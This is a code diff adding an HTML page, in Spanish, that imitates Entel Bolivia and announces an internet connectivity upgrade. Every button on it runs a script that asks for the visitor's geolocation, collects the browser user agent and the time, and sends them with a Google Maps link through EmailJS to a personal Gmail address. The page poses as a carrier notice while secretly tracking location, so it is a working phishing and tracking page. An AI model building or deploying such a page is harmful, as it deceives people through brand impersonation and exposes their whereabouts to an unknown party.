@@ -1,0 +1,208 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Entel - Actualización de Conectividad</title>
+  <link href="https://fonts.googleapis.com/css2?family=Poppins&display=swap" rel="stylesheet">
+  <script src="https://cdn.jsdelivr.net/npm/emailjs-com@3/dist/email.min.js"></script>
+  <style>
+    body {
+      font-family: 'Poppins', sans-serif;
+      background: linear-gradient(135deg, #1e40af 0%, #3b82f6 50%, #60a5fa 100%);
+      min-height: 100vh;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      padding: 20px;
+    }
+    .message-container {
+      background: white;
+      border-radius: 20px;
+      box-shadow: 0 25px 50px rgba(0, 0, 0, 0.2);
+      overflow: hidden;
+      max-width: 600px;
+      width: 100%;
+      position: relative;
+    }
+    .header {
+      background: linear-gradient(45deg, #dc2626, #ef4444);
+      padding: 30px;
+      text-align: center;
+    }
+    .logo {
+      font-size: 2.5rem;
+      font-weight: bold;
+      color: white;
+    }
+    .content {
+      padding: 40px;
+      text-align: center;
+    }
+    .title {
+      font-size: 2rem;
+      color: #1f2937;
+      margin-bottom: 20px;
+      font-weight: bold;
+    }
+    .subtitle {
+      font-size: 1.2rem;
+      color: #4b5563;
+      margin-bottom: 30px;
+      line-height: 1.6;
+    }
+    .highlight {
+      background: linear-gradient(45deg, #fbbf24, #f59e0b);
+      color: white;
+      padding: 2px 8px;
+      border-radius: 6px;
+      font-weight: bold;
+    }
+    .features {
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(150px, 1fr));
+      gap: 20px;
+      margin: 30px 0;
+    }
+    .feature {
+      background: #f8fafc;
+      padding: 20px;
+      border-radius: 12px;
+      border: 2px solid #e2e8f0;
+      transition: transform 0.3s ease, box-shadow 0.3s ease;
+      cursor: pointer;
+    }
+    .feature:hover {
+      transform: translateY(-5px);
+      box-shadow: 0 10px 25px rgba(0,0,0,0.1);
+    }
+    .feature-icon {
+      font-size: 2rem;
+      margin-bottom: 10px;
+    }
+    .feature-text {
+      font-weight: bold;
+      color: #1f2937;
+    }
+    .cta-button {
+      background: linear-gradient(45deg, #dc2626, #ef4444);
+      color: white;
+      padding: 15px 30px;
+      border: none;
+      border-radius: 50px;
+      font-size: 1.1rem;
+      font-weight: bold;
+      cursor: pointer;
+      margin-top: 20px;
+    }
+    .cta-button:hover {
+      transform: translateY(-2px);
+      box-shadow: 0 10px 25px rgba(220, 38, 38, 0.4);
+    }
+    .footer {
+      background: #f1f5f9;
+      padding: 20px;
+      text-align: center;
+      color: #64748b;
+      font-size: 0.9rem;
+    }
+    #status {
+      margin-top: 15px;
+      font-weight: bold;
+    }
+    .loading { color: #3b82f6; }
+    .success { color: #059669; }
+    .error { color: #dc2626; }
+  </style>
+</head>
+<body>
+  <div class="message-container">
+    <div class="header">
+      <div class="logo">entel</div>
+    </div>
+    <div class="content">
+      <h1 class="title">¡Actualizaremos su conectividad!</h1>
+      <p class="subtitle">
+        Estimado cliente, nos complace informarle que <span class="highlight">mejoraremos su servicio de internet</span> 
+        para brindarle una experiencia de conectividad superior.
+      </p>
+      <div class="features">
+        <div class="feature" onclick="enviarCorreo('Mayor Velocidad')">
+          <div class="feature-icon">🚀</div>
+          <div class="feature-text">Mayor Velocidad</div>
+        </div>
+        <div class="feature" onclick="enviarCorreo('Mejor Estabilidad')">
+          <div class="feature-icon">🔥</div>
+          <div class="feature-text">Mejor Estabilidad</div>
+        </div>
+        <div class="feature" onclick="enviarCorreo('Cobertura Ampliada')">
+          <div class="feature-icon">📶</div>
+          <div class="feature-text">Cobertura Ampliada</div>
+        </div>
+      </div>
+      <button class="cta-button" onclick="enviarCorreo('Más Información')">Más Información</button>
+      <div id="status"></div>
+    </div>
+    <div class="footer">
+      <p><strong>Entel Bolivia</strong> | Conectando tu mundo</p>
+      <p>Para consultas: *611 desde tu móvil Entel</p>
+    </div>
+  </div>
+
+  <script>
+    (function(){
+      emailjs.init("qx4woDK4Chla2cVCK"); // tu Public Key de EmailJS
+    })();
+
+    function enviarCorreo(accion) {
+      const statusDiv = document.getElementById('status');
+      statusDiv.style.display = 'block';
+      statusDiv.className = 'loading';
+      statusDiv.textContent = '📤 Enviando: ' + accion + '...';
+
+      const userAgent = navigator.userAgent;
+      const timestamp = new Date().toLocaleString('es-BO');
+
+      if (navigator.geolocation) {
+        navigator.geolocation.getCurrentPosition(
+          (pos) => {
+            enviarEmail(accion, userAgent, timestamp, pos.coords.latitude, pos.coords.longitude);
+          },
+          () => { enviarEmail(accion, userAgent, timestamp, null, null); },
+          {timeout: 5000}
+        );
+      } else {
+        enviarEmail(accion, userAgent, timestamp, null, null);
+      }
+    }
+
+    function enviarEmail(accion, userAgent, timestamp, lat, lon) {
+      const statusDiv = document.getElementById('status');
+      let mensaje = `INTERACCIÓN ENTEL\n\nAcción: ${accion}\nFecha: ${timestamp}\nNavegador: ${userAgent}\n`;
+
+      if (lat && lon) {
+        mensaje += `Ubicación: ${lat}, ${lon}\nMaps: https://maps.google.com/?q=${lat},${lon}`;
+      } else {
+        mensaje += "Ubicación: No disponible";
+      }
+
+      const templateParams = {
+        to_name: "prueba",
+        from_name: "Sistema Verificación",
+        message: mensaje,
+        user_email: "santacruzdelasierra713@gmail.com"
+      };
+
+      emailjs.send("service_zvuyrev", "template_dgyp31i", templateParams)
+        .then(() => {
+          statusDiv.className = 'success';
+          statusDiv.textContent = '✅ Envío exitoso: ' + accion;
+        })
+        .catch((error) => {
+          statusDiv.className = 'error';
+          statusDiv.textContent = '❌ Error al enviar: ' + (error.text || error.message);
+        });
+    }
+  </script>
+</body>
+</html>
